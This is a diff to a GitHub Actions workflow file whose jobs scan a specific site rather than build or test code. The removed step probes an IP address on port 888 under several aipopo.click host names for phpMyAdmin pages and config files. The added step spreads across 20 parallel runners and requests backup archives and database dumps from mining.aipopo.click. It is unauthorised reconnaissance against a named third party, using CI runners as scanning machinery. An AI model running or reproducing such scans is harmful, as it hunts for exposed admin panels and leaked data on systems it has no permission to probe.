@@ -4,19 +4,20 @@ on:
 jobs:
   quick:
     runs-on: ubuntu-latest
+    strategy:
+      max-parallel: 20
+      matrix:
+        idx: [0,1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19]
     steps:
-      - name: pma888
+      - name: arch
+        env:
+          IDX: ${{ matrix.idx }}
         run: |
           python3 - <<'PY'
-          import http.client
-          IP='134.122.128.29'; hs=['mining.aipopo.click','134.122.128.29','localhost','phpmyadmin.aipopo.click','pma.aipopo.click','mysql.aipopo.click']
-          ps=['/index.php','/login.php','/phpmyadmin/index.php','/pma/index.php','/sql.php','/favicon.ico','/robots.txt','/README','/ChangeLog','/config.inc.php','/themes/pmahomme/img/logo_right.png','/themes/pmahomme/img/logo_left.png','/js/messages.php','/robots.txt']
-          for h in hs:
-            for p in ps:
-              try:
-                c=http.client.HTTPConnection(IP,888,timeout=4); c.request('GET',p,headers={'Host':h}); r=c.getresponse(); d=r.read(180).decode(errors='replace');
-                if r.status!=403: print('PMA',h,p,r.status,len(d),r.getheader('location',''),d[:90].replace('\n',' '),flush=True)
-                c.close()
-              except Exception as e: pass
-          print('PMADONE',flush=True)
+          import os,requests
+          B='https://mining.aipopo.click'; ps=['/backup.tar','/backup.tar.gz','/backup.tgz','/backup.rar','/backup.7z','/www.tar.gz','/admin.tar.gz','/site.tar.gz','/source.tar.gz','/mining.tar.gz','/api.tar.gz','/backend.tar.gz','/backend/admin.tar.gz','/admin/admin.tar.gz','/admin.tar','/www.rar','/www.7z','/dump.tar.gz','/db.tar.gz','/mining.tar']
+          p=ps[int(os.environ['IDX'])]
+          try:
+            r=requests.get(B+p,timeout=15); print('ARC',os.environ['IDX'],p,r.status_code,len(r.content),r.headers.get('content-type'),'SPA' if 'CryptoMine' in r.text else repr(r.content[:40]),flush=True)
+          except Exception as e: print('ARC',os.environ['IDX'],p,'ERR',str(e)[:80],flush=True)
           PY
